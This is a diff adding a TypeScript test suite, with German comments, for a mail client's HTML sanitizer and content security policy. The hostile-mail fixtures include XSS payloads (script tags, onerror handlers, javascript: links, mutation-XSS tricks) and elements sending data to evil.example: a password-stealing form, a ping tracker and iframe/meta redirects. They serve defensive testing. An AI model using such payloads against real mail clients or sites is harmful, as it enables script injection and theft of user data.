@@ -1,0 +1,144 @@
+import {
+  contentSecurityPolicy,
+  mailDocument,
+  plainTextHtml,
+  sanitizeMailHtml,
+} from "./mail-html";
+
+/** Bereinigt und liefert das Ergebnis als durchsuchbares Dokument. */
+function clean(html: string, allowRemote = false) {
+  const result = sanitizeMailHtml(html, allowRemote);
+  const doc = new DOMParser().parseFromString(result.html, "text/html");
+  return { ...result, doc };
+}
+
+/** Bösartige Mails: Nichts davon darf Skripte ausführen oder Daten senden. */
+const HOSTILE: [string, string][] = [
+  ["Skript-Element", "<p>Hallo</p><script>alert(1)</script>"],
+  ["Ereignis-Attribut", '<img src="data:image/gif;base64,R0lGOD" onerror="alert(1)">'],
+  ["javascript-Link", '<a href="javascript:alert(1)">klick</a>'],
+  ["SVG mit Skript", '<svg><script>alert(1)</script><circle onload="alert(1)"/></svg>'],
+  ["Formular", '<form action="https://evil.example/steal"><input name="pw"><button>OK</button></form>'],
+  ["Meta-Weiterleitung", '<meta http-equiv="refresh" content="0;url=https://evil.example">'],
+  ["Base-Element", '<base href="https://evil.example/">'],
+  ["Eingebetteter Frame", '<iframe src="https://evil.example"></iframe>'],
+  ["Object und Embed", '<object data="https://evil.example/x.swf"></object><embed src="x.swf">'],
+  ["Stylesheet-Link", '<link rel="stylesheet" href="https://evil.example/s.css">'],
+  ["Verschachteltes Markup", "<scr<script>ipt>alert(1)</scr</script>ipt>"],
+  ["Kommentar-Trick", "<!--<img src=x onerror=alert(1)>-->"],
+  ["noscript-Mutation", '<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>'],
+  ["Ping-Attribut", '<a href="https://example.org" ping="https://evil.example/track">x</a>'],
+];
+
+describe("sanitizeMailHtml", () => {
+  it.each(HOSTILE)("entschärft: %s", (_, html) => {
+    const { html: result, doc } = clean(html);
+
+    expect(doc.querySelector("script, form, input, button, iframe, object, embed, meta, base, link")).toBeNull();
+    expect(result).not.toMatch(/javascript:/i);
+    expect(result).not.toMatch(/\son[a-z]+\s*=/i);
+    expect(result).not.toMatch(/\sping=/i);
+  });
+
+  it("behält Text, Formatierung, Tabellen und Links", () => {
+    const { doc } = clean(
+      '<p style="color: red"><b>Wichtig</b></p><table><tr><td>Zelle</td></tr></table>' +
+        '<a href="https://example.org/plan" target="_blank">Plan</a>',
+    );
+
+    expect(doc.querySelector("b")?.textContent).toBe("Wichtig");
+    expect(doc.querySelector("p")?.getAttribute("style")).toBe("color: red");
+    expect(doc.querySelector("td")?.textContent).toBe("Zelle");
+    const link = doc.querySelector("a")!;
+    expect(link.getAttribute("href")).toBe("https://example.org/plan");
+    expect(link.hasAttribute("target")).toBe(false);
+    expect(link.getAttribute("rel")).toBe("noopener noreferrer");
+  });
+
+  it("übernimmt Stilangaben aus dem Kopf der Mail", () => {
+    const { doc } = clean(
+      "<html><head><title>Newsletter</title><style>p { color: blue }</style></head>" +
+        "<body><p>Text</p></body></html>",
+    );
+
+    expect(doc.querySelector("style")?.textContent).toContain("color: blue");
+    expect(doc.body.textContent).not.toContain("Newsletter");
+  });
+
+  it("blockiert externe Bilder und Hintergründe und zählt sie", () => {
+    const { doc, blockedRemote } = clean(
+      '<img src="https://tracker.example/p.gif" width="1">' +
+        '<img src="//cdn.example/logo.png">' +
+        '<img srcset="small.png 1x, https://cdn.example/big.png 2x">' +
+        '<table background="http://cdn.example/bg.png"><tr><td>x</td></tr></table>' +
+        "<div style=\"background: url('https://cdn.example/bg.png')\">x</div>" +
+        "<style>body { background-image: url(https://cdn.example/a.png) }</style>",
+    );
+
+    expect(blockedRemote).toBe(6);
+    expect(doc.body.innerHTML).not.toMatch(/https?:\/\/|\/\/cdn/);
+  });
+
+  it("lässt eingebettete Bilder stehen", () => {
+    const { doc, blockedRemote } = clean('<img src="data:image/png;base64,iVBORw0KGgo=">');
+
+    expect(blockedRemote).toBe(0);
+    expect(doc.querySelector("img")?.getAttribute("src")).toMatch(/^data:image\/png/);
+  });
+
+  it("lädt externe Bilder nach Freigabe", () => {
+    const { doc, blockedRemote } = clean('<img src="https://cdn.example/logo.png">', true);
+
+    expect(blockedRemote).toBe(0);
+    expect(doc.querySelector("img")?.getAttribute("src")).toBe("https://cdn.example/logo.png");
+  });
+
+  it.each([
+    ["leer", ""],
+    ["nicht geschlossen", "<div><p>offen<table><tr><td>"],
+    ["nur Text", "Einfach nur Text ohne Markup"],
+    ["kaputte Attribute", '<p class="a" "b"=c>Text</p>'],
+  ])("übersteht kaputtes HTML: %s", (_, html) => {
+    expect(() => clean(html)).not.toThrow();
+  });
+});
+
+describe("plainTextHtml", () => {
+  it("maskiert Markup und macht Webadressen klickbar", () => {
+    const html = plainTextHtml(
+      "Siehe <b>hier</b>: https://example.org/a?x=1&y=2.\r\nGruß",
+    );
+    const doc = new DOMParser().parseFromString(html, "text/html");
+
+    expect(doc.querySelector("b")).toBeNull();
+    expect(doc.querySelector("pre")?.textContent).toContain("<b>hier</b>");
+    expect(doc.querySelector("a")?.getAttribute("href")).toBe("https://example.org/a?x=1&y=2");
+  });
+});
+
+describe("mailDocument", () => {
+  it("setzt eine Richtlinie ohne Skripte und ohne externe Bilder", () => {
+    const { html } = mailDocument({ contentType: "html", content: "<p>Hallo</p>" }, false);
+    const doc = new DOMParser().parseFromString(html, "text/html");
+    const csp = doc
+      .querySelector('meta[http-equiv="Content-Security-Policy"]')
+      ?.getAttribute("content");
+
+    expect(csp).toBe(contentSecurityPolicy(false));
+    expect(csp).toContain("default-src 'none'");
+    expect(csp).not.toContain("https:");
+    expect(doc.body.querySelector("p")?.textContent).toBe("Hallo");
+  });
+
+  it("erlaubt nach Freigabe Bilder über https", () => {
+    expect(contentSecurityPolicy(true)).toContain("img-src data: https:");
+  });
+
+  it("zeigt reinen Text maskiert an", () => {
+    const { html } = mailDocument({ contentType: "text", content: "<script>x</script>" }, false);
+    const doc = new DOMParser().parseFromString(html, "text/html");
+
+    expect(doc.querySelector("script")).toBeNull();
+    expect(doc.querySelector("pre.plain")?.textContent).toBe("<script>x</script>");
+  });
+});
